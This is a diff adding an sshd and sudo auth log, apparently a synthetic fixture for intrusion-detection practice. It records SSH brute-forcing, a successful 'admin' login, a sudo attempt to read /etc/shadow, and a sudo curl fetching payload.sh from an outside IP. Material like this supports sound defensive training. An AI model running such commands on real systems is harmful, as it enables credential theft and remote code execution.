@@ -1,0 +1,65 @@
+Dec 03 02:47:32 kali sshd[3407]: Accepted password for mina from 192.168.1.15 port 51000 ssh2
+Dec 03 02:47:32 kali sudo[4812]:    mina : TTY=pts/0 ; PWD=/home/mina ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 03 02:51:32 kali sshd[4605]: Accepted password for mina from 192.168.1.15 port 51001 ssh2
+Dec 03 02:51:32 kali sudo[5019]:    mina : TTY=pts/0 ; PWD=/home/mina ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 03 03:12:32 kali sshd[2994]: Failed password for mina from 192.168.1.15 port 51220 ssh2
+Dec 03 03:27:32 kali sshd[6999]: Accepted password for mina from 192.168.1.15 port 51221 ssh2
+Dec 03 03:52:32 kali sshd[2314]: Invalid user admin from 45.155.204.17 port 40000
+Dec 03 03:52:44 kali sshd[5341]: Invalid user test from 45.155.204.17 port 40001
+Dec 03 03:52:56 kali sshd[4785]: Invalid user oracle from 45.155.204.17 port 40002
+Dec 03 03:53:08 kali sshd[5780]: Invalid user postgres from 45.155.204.17 port 40003
+Dec 03 03:53:20 kali sshd[1298]: Invalid user ftpuser from 45.155.204.17 port 40004
+Dec 03 03:53:32 kali sshd[7668]: Invalid user guest from 45.155.204.17 port 40005
+Dec 03 04:07:32 kali sshd[4617]: Failed password for admin from 45.155.204.17 port 44200 ssh2
+Dec 03 04:07:47 kali sshd[5021]: Failed password for root from 45.155.204.17 port 44201 ssh2
+Dec 03 04:08:02 kali sshd[2442]: Failed password for mina from 45.155.204.17 port 44202 ssh2
+Dec 03 04:08:17 kali sshd[1488]: Invalid user test from 45.155.204.17 port 44203
+Dec 03 04:08:32 kali sshd[4280]: Failed password for ubuntu from 45.155.204.17 port 44204 ssh2
+Dec 03 04:08:47 kali sshd[6354]: Failed password for admin from 45.155.204.17 port 44205 ssh2
+Dec 03 04:09:02 kali sshd[6559]: Failed password for admin from 45.155.204.17 port 44206 ssh2
+Dec 03 04:09:17 kali sshd[6669]: Failed password for admin from 45.155.204.17 port 44207 ssh2
+Dec 03 04:09:32 kali sshd[2730]: Failed password for root from 45.155.204.17 port 44208 ssh2
+Dec 03 04:09:47 kali sshd[6515]: Failed password for mina from 45.155.204.17 port 44209 ssh2
+Dec 03 04:10:02 kali sshd[5965]: Failed password for test from 45.155.204.17 port 44210 ssh2
+Dec 03 04:10:17 kali sshd[4118]: Invalid user ubuntu from 45.155.204.17 port 44211
+Dec 03 04:10:32 kali sshd[4661]: Failed password for admin from 45.155.204.17 port 44212 ssh2
+Dec 03 04:10:47 kali sshd[3173]: Failed password for admin from 45.155.204.17 port 44213 ssh2
+Dec 03 04:11:02 kali sshd[1575]: Failed password for admin from 45.155.204.17 port 44214 ssh2
+Dec 03 04:11:17 kali sshd[4074]: Failed password for root from 45.155.204.17 port 44215 ssh2
+Dec 03 04:11:32 kali sshd[6794]: Failed password for mina from 45.155.204.17 port 44216 ssh2
+Dec 03 04:11:47 kali sshd[1297]: Failed password for test from 45.155.204.17 port 44217 ssh2
+Dec 03 04:12:02 kali sshd[4119]: Failed password for ubuntu from 45.155.204.17 port 44218 ssh2
+Dec 03 04:12:17 kali sshd[1244]: Failed password for admin from 45.155.204.17 port 44219 ssh2
+Dec 03 04:12:32 kali sshd[1707]: Failed password for admin from 45.155.204.17 port 44220 ssh2
+Dec 03 04:12:47 kali sshd[2119]: Failed password for admin from 45.155.204.17 port 44221 ssh2
+Dec 03 04:13:02 kali sshd[7880]: Failed password for root from 45.155.204.17 port 44222 ssh2
+Dec 03 04:13:17 kali sshd[6735]: Failed password for mina from 45.155.204.17 port 44223 ssh2
+Dec 03 04:13:32 kali sshd[3342]: Invalid user test from 45.155.204.17 port 44224
+Dec 03 04:13:47 kali sshd[2224]: Failed password for ubuntu from 45.155.204.17 port 44225 ssh2
+Dec 03 04:14:02 kali sshd[7693]: Failed password for admin from 45.155.204.17 port 44226 ssh2
+Dec 03 04:14:17 kali sshd[3266]: Failed password for admin from 45.155.204.17 port 44227 ssh2
+Dec 03 04:14:32 kali sshd[2945]: Failed password for admin from 45.155.204.17 port 44228 ssh2
+Dec 03 04:14:47 kali sshd[2165]: Failed password for root from 45.155.204.17 port 44229 ssh2
+Dec 03 04:15:02 kali sshd[1769]: Failed password for mina from 45.155.204.17 port 44230 ssh2
+Dec 03 04:15:17 kali sshd[8480]: Failed password for test from 45.155.204.17 port 44231 ssh2
+Dec 03 04:15:32 kali sshd[2174]: Invalid user ubuntu from 45.155.204.17 port 44232
+Dec 03 04:15:47 kali sshd[3180]: Failed password for admin from 45.155.204.17 port 44233 ssh2
+Dec 03 04:16:02 kali sshd[3626]: Failed password for admin from 45.155.204.17 port 44234 ssh2
+Dec 03 04:16:17 kali sshd[4618]: Failed password for admin from 45.155.204.17 port 44235 ssh2
+Dec 03 04:16:32 kali sshd[7194]: Failed password for root from 45.155.204.17 port 44236 ssh2
+Dec 03 04:16:47 kali sshd[5243]: Failed password for mina from 45.155.204.17 port 44237 ssh2
+Dec 03 04:17:02 kali sshd[7489]: Invalid user test from 45.155.204.17 port 44238
+Dec 03 04:17:17 kali sshd[5500]: Failed password for ubuntu from 45.155.204.17 port 44239 ssh2
+Dec 03 04:27:32 kali sshd[4371]: Failed password for root from 103.86.48.9 port 53000 ssh2
+Dec 03 04:27:50 kali sshd[6216]: Failed password for root from 103.86.48.9 port 53001 ssh2
+Dec 03 04:28:08 kali sshd[1630]: Failed password for root from 103.86.48.9 port 53002 ssh2
+Dec 03 04:28:26 kali sshd[4256]: Failed password for root from 103.86.48.9 port 53003 ssh2
+Dec 03 04:28:44 kali sshd[5146]: Failed password for root from 103.86.48.9 port 53004 ssh2
+Dec 03 04:29:02 kali sshd[6157]: Failed password for root from 103.86.48.9 port 53005 ssh2
+Dec 03 04:29:20 kali sshd[2409]: Failed password for root from 103.86.48.9 port 53006 ssh2
+Dec 03 04:37:32 kali sshd[1985]: Failed password for admin from 45.155.204.17 port 45500 ssh2
+Dec 03 04:37:32 kali sshd[4341]: Failed password for admin from 45.155.204.17 port 45501 ssh2
+Dec 03 04:37:44 kali sshd[1863]: Accepted password for admin from 45.155.204.17 port 45502 ssh2
+Dec 03 04:39:32 kali sudo[3530]:    admin : 3 incorrect password attempts ; TTY=pts/2 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Dec 03 04:40:02 kali sudo[7689]:    admin : TTY=pts/2 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/curl http://185.220.101.4/payload.sh -o /tmp/p.sh
+Dec 03 03:17:32 kali sshd[7639]: Accepted password for mina from 197.35.88.120 port 52200 ssh2
